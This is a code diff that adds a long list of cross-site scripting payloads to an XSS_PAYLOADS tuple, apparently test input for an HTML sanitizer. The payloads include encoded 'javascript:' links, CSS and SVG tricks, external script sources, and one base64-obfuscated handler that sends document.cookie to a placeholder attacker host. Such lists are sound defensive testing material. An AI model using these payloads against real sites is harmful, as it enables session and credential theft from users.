@@ -142,4 +142,73 @@ XSS_PAYLOADS = (
     "<![CDATA[><img src=x onerror=alert(1)>]]>",
     "<img/src='x'/onerror='alert(1)'>",
     "<p style='position:fixed;inset:0' id=x name=x is=x slot=x part=x>overlay</p>",
+    "<SCRIPT SRC=https://example.com/xss-test.js></SCRIPT>",
+    (
+        '<a href="&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#10'
+        '8;&#101;&#114;&#116;&#40;&#39;&#88;&#83;&#83;&#39;&#41;">Click Me!</a>'
+    ),
+    (
+        '<a href="&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#000010'
+        "5&#0000112&#0000116&#0000058&#0000097&#0000108&#0000101&#0000114&#0000116&#00000"
+        '40&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041">Click Me</a>'
+    ),
+    (
+        '<a href="&#x6A&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x70&#x74&#x3A&#x61&#x6C&#x65&'
+        '#x72&#x74&#x28&#x27&#x58&#x53&#x53&#x27&#x29">Click Me</a>'
+    ),
+    "<a href=\"jav\tascript:alert('XSS');\">Click Me</a>",
+    "<a href=\"jav&#x09;ascript:alert('XSS');\">Click Me</a>",
+    "<a href=\"jav&#x0A;ascript:alert('XSS');\">Click Me</a>",
+    "<a href=\"jav&#x0D;ascript:alert('XSS');\">Click Me</a>",
+    "<a href=\" &#14;  javascript:alert('XSS');\">Click Me</a>",
+    "\\\";alert('XSS');//",
+    (
+        '<STYLE\xa0type="text/css">BODY{background:url("javascript:alert(\'XSS\')")}</STYLE>\n<'
+        'STYLE type="text/css">BODY{background:url("<javascript:alert>(\'XSS\')")}</STYLE>'
+    ),
+    (
+        "<DIV\xa0STYLE=\"background-image:\\0075\\0072\\006C\\0028'\\006a\\0061\\0076\\0061\\0073\\0063"
+        "\\0072\\0069\\0070\\0074\\003a\\0061\\006c\\0065\\0072\\0074\\0028.1027\\0058.1053\\0053\\0027"
+        "\\0029'\\0029\">"
+    ),
+    (
+        '<EMBED\xa0SRC="data:image/svg+xml;base64,PHN2ZyB4bWxuczpzdmc9Imh0dH\xa0A6Ly93d3cudzMub'
+        "3JnLzIwMDAvc3ZnIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcv\xa0MjAwMC9zdmciIHhtbG5zOnhsaW5r"
+        "PSJodHRwOi8vd3d3LnczLm9yZy8xOTk5L3hs\xa0aW5rIiB2ZXJzaW9uPSIxLjAiIHg9IjAiIHk9IjAiIHd"
+        "pZHRoPSIxOTQiIGhlaWdodD0iMjAw\xa0IiBpZD0ieHNzIj48c2NyaXB0IHR5cGU9InRleHQvZWNtYXNjcm"
+        'lwdCI+YWxlcnQoIlh\xa0TUyIpOzwvc2NyaXB0Pjwvc3ZnPg=="\xa0type="image/svg+xml"\xa0AllowScrip'
+        'tAccess="always"></EMBED>'
+    ),
+    '<SCRIPT\xa0a=">"\xa0\'\'\xa0SRC="httx://xss.rocks/xss.js"></SCRIPT>',
+    '<SCRIPT\xa0a=">\'>"\xa0SRC="httx://xss.rocks/xss.js"></SCRIPT>',
+    '<A\xa0HREF="http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D">XSS</A>',
+    '<A\xa0HREF="http://1113982867/">XSS</A>',
+    '<A\xa0HREF="http://0x42.0x0000066.0x7.0x93/">XSS</A>',
+    '<A\xa0HREF="http://0102.0146.0007.00000223/">XSS</A>',
+    (
+        "<img\xa0onload=\"eval(atob('ZG9jdW1lbnQubG9jYXRpb249Imh0dHA6Ly9saXN0ZXJuSVAvIitkb2N1"
+        "bWVudC5jb29raWU='))\">"
+    ),
+    '<A\xa0HREF="http://google.com/">XSS</A>',
+    '<A\xa0HREF="http://www.google.com./">XSS</A>',
+    "<A\xa0HREF=\"javascript:document.location='http://www.google.com/'\">XSS</A>",
+    '<A\xa0HREF="http://www.google.com/ogle.com/">XSS</A>',
+    (
+        '<a href="/share?content_type=1&title=This is a regular title&amp;content_type=1;'
+        'alert(1)">Share</a>'
+    ),
+    "<DIV\xa0STYLE=\"background-image:\xa0url(\x01javascript:alert('XSS'))\">",
+    (
+        '<XML\xa0ID="xss"><I><B><IMG\xa0SRC="javas<!--\xa0-->cript:alert(\'XSS\')"></B></I></XML>\n<S'
+        'PAN\xa0DATASRC="#xss"\xa0DATAFLD="B"\xa0DATAFORMATAS="HTML"></SPAN>'
+    ),
+    (
+        '<XML\xa0SRC="xsstest.xml"\xa0ID=I></XML>\n<SPAN\xa0DATASRC=#I\xa0DATAFLD=C\xa0DATAFORMATAS=HTML>'
+        "</SPAN>"
+    ),
+    "/?param=<javascript:alert(document.cookie>)",
+    "/?param=<data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4=",
+    ("<svg><script xlink:href=data&colon;,window.open('https://www.google.com/')></script"),
+    "<script x> alert(1) </script 1=2",
+    "&#96;`${alert``}`&#96;",
 )
